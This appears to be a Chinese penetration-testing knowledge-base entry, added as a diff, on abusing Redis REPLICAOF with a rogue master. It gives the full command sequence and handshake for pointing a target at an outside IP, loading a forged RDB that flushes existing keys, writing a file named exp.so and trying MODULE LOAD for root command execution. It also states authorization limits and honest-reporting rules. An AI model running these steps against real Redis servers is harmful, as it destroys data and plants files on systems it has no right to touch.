@@ -1,0 +1,118 @@
+# Redis 全权限 + REPLICAOF → 伪造 master：数据全覆盖与任意文件落盘
+
+## 0. 一句话结论
+
+持有 Redis 全权限（`+@all`、`CONFIG` 未改名）后，`REPLICAOF <外部IP> <port>` 会让目标**主动外连**并完成一次复制全量同步：
+
+1. 伪造 master 投递一个合法 RDB bulk，目标将其作为全量数据集加载（**Flushing 现有 db0/db15 键，DBSIZE 1→0**）——即任意的数据覆盖/清空原语；
+2. `CONFIG SET dbfilename <名字>` 可控制落盘文件名，配合一次复制即可向 `dir`（本例容器 `/data`）写入**验证者完全可控内容的文件**（创建模式 0644）；
+3. `MODULE LOAD` 在 Redis 6.2.24 上因文件无执行位被 `module.c` 拒绝（详见 kb#29657），故本链**止步于数据覆盖 + 任意文件落盘，未取得容器命令执行**。
+
+## 1. 前置条件
+
+- `AUTH <pwd>` 可登录，且 `ACL LIST` 显示 `user default on ... ~* &* +@all`。
+- `CONFIG` 未被 `rename-command` 改名；`protected-mode=no`、`bind=""`（否则 `REPLICAOF` 后目标可能拒绝外连）。
+- 验证侧需一台**目标可达的公网 TCP 监听端点**（本例 `83.141.71.57:443`，`iptables -P INPUT ACCEPT`），能跑真 RESP 解析的 rogue master。
+- ⚠️ **同步会 Flushing 目标原有键**：动手前必须 `DBSIZE` + `INFO keyspace` 记基线，确认无业务数据或已获授权。
+- 通道：python3 原生 socket 直连 RESP（不经代理），串行、单发即可。
+
+## 2. 操作序列（含判据）
+
+```python
+# 0) 基线（务必先做）
+#   AUTH <pwd>
+#   ACL LIST            -> user default on nopass ~* &* +@all
+#   CONFIG GET rename-command / dir / dbfilename
+#   DBSIZE
+#   INFO keyspace
+#   记录: db0:keys=1 / db1:keys=1(expires=1) / db15:keys=1, DBSIZE=1
+
+# 1) 落盘文件名可控
+CONFIG SET dbfilename exp.so        # -> +OK
+CONFIG GET dbfilename               # -> exp.so
+
+# 2) 起 rogue master（真 RESP 解析，不能用「每行回 +OK」的假实现）
+#    python3 rogue_master_443.py --port 443 --payload exp.so --mode plain --hold 25 --log rogue_443.jsonl
+#    握手预期：
+#      <- PING
+#      -> +PONG
+#      <- REPLCONF listening-port 6379
+#      -> +OK
+#      <- REPLCONF capa eof capa psyncontrol channel
+#      -> +OK
+#      <- PSYNC ? -1
+#      -> +FULLRESYNC <40字节 replid> 0
+#      -> $50592\r\n<payload bytes>          # 必须按 bulk 长度精确投递
+
+# 3) 目标是 slave，外连成立
+REPLICAOF 83.141.71.57 443          # -> +OK
+INFO replication                    # -> role:slave / master_host:83.141.71.57 /
+                                    #    master_port:443 / master_sync_in_progress:1 -> 0
+                                    #    slave_read_only:1
+
+# 4) 同步完成后的数据面（真实覆盖）
+DBSIZE                              # -> 0
+INFO keyspace                       # -> 仅剩 db1:keys=1,expires=1（业务端持续续期的锁键）
+                                    #    db0 / db15 两键已被 Flushing 清除
+
+# 5) 尝试升格（6.2.24 会失败，见 kb#29657）
+MODULE LOAD /data/exp.so            # -> -ERR Error loading the extension. Please check the server logs.
+MODULE LIST                         # -> (empty)
+COMMAND INFO system.exec            # -> [null]
+
+# 6) 无条件收尾
+REPLICAOF NO ONE                    # -> +OK
+CONFIG SET dbfilename export.rdb    # -> +OK（回读一致）
+PING                                # -> +PONG
+INFO replication                    # -> role:master, connected_slaves:0
+```
+
+## 3. 判据（哪些现象算成立）
+
+| 观察点 | 阳性 | 说明 |
+|---|---|---|
+| `REPLICAOF` 回 `+OK` | 命令被接受 | 仅代表命令层通过，不等于外连成功 |
+| rogue 侧出现 `peer=<目标IP>:<port>` | **出向能力成立** | 目标主动连出，无出向白名单 |
+| rogue 侧 `payload_sent bytes=50592 framing=$50592` | **投递完成** | 目标收满 bulk 才断开 |
+| 目标端断开后重连 3–5 次 | **已进入 rdbLoad** | 说明完整接收后开始加载 |
+| `master_sync_in_progress` 1→0 | 同步结束 | `master_link_status` 可能仍是 down（伪造 master 已退出，正常） |
+| `DBSIZE` 下降 / `INFO keyspace` 键消失 | **全量覆盖生效** | 这是决定性证据，务必前后对比 |
+| `/data/<dbfilename>` 权限 0644 且 md5 与 payload 一致 | 任意文件落盘成立 | 同版本复刻可本地验证；目标侧为间接证据 |
+
+## 4. 任意文件落盘的边界（必须如实写）
+
+- 落盘文件名由 `CONFIG SET dbfilename` 控制，内容由投递的 RDB bulk 决定。
+- 创建路径 `src/replication.c:2492`：`open(tmpfile, O_CREAT|O_WRONLY|O_EXCL, 0644)` ⇒ **文件权限恒 0644，无执行位**。
+- Redis 命令面无 `chmod`，因此 `MODULE LOAD` 会被 `src/module.c:8574-8579` 的 `stat` 执行位校验拒绝：日志 `Module ... failed to load: It does not have execute permissions.`
+- 同版本本地复刻验证：同文件 `chmod 755` 后 `MODULE LOAD` → `+OK`，`system.exec id` → `uid=0(root)`，证明 payload/ABI/glibc 都没问题，唯一差异是文件模式位。
+- **结论**：6.2.24 上这条链是「可投递、不可加载」，不要把它写成 RCE。
+
+## 5. 影响与定级
+
+- ✅ 数据面：可对目标实例做**任意全量覆盖/清空**（实测 db0/db15 被清），属可控的数据破坏原语（DoS/篡改，取决于投递的 RDB 内容）。
+- ✅ 文件面：可向 `dir`（容器可写卷）落任意内容、任意名字的文件（0644）。
+- ⚠️ 未取得：容器命令执行（执行位闸门）。
+- 定级：**high**（数据覆盖 + 任意文件写），但汇报时必须写明「未拿到 RCE」。
+
+## 6. 证伪条件
+
+- `REPLICAOF` 返回 `ERR`（被 rename/禁用），或 `INFO replication` 始终无 `master_host`；
+- rogue 侧始终无 `conn`（目标出向被防火墙/白名单挡死，属「不可判定」而不是「无漏洞」）；
+- 同步后 `DBSIZE` 不变（说明 RDB 未被加载，需查 bulk 长度/framing 是否错）；
+- 落盘文件权限带 x 位（说明挂载/ACL 特殊，此时 MODULE LOAD 可能成功，反而是升级信号）。
+
+## 7. 失败时的常见原因（按频率）
+
+1. **rogue master 用假 RESP 实现**：把每个输入行都回 `+OK`，在 `PSYNC` 处 desync，目标不会进入 rdbLoad。
+2. **bulk 长度写错**：`$<len>` 必须与实际字节数严格一致，否则目标解析失败或挂死。
+3. **没做基线对比**：同步后不知道原来有哪些键，无法证明覆盖发生。
+4. **忘了 `REPLICAOF NO ONE`**：目标长期处于 `slave_read_only=1`，业务写入全失败；这是最容易造成生产影响的收尾遗漏。
+5. **`CONFIG SET dbfilename` 写成带路径**：Redis 只接受文件名，路径由 `dir` 决定。
+6. **把 `MODULE LOAD` 失败归因为挂载/架构**：先看服务端日志是否是 `It does not have execute permissions`，再用同版本复刻 + `chmod 755` 对照。
+7. **走代理连 Redis**：代理的 CONNECT 200 是假成功，必须用原生 socket 读到真实 RESP 回显。
+
+## 8. 红线与副作用披露
+
+- 全量同步是**破坏性动作**：会清空目标现有键。只在授权范围、且确认无业务数据时执行；执行前记录 `DBSIZE` / `INFO keyspace` 基线，事后如实披露被清掉的键。
+- 落盘的 `<dbfilename>` 文件无法经 Redis 命令删除（无删除原语），会在容器 `/data` 留下残留，必须在报告中登记。
+- 同步期间 `slave_read_only=1`，业务侧写会失败，操作窗口应尽量短，结束立即 `REPLICAOF NO ONE`。
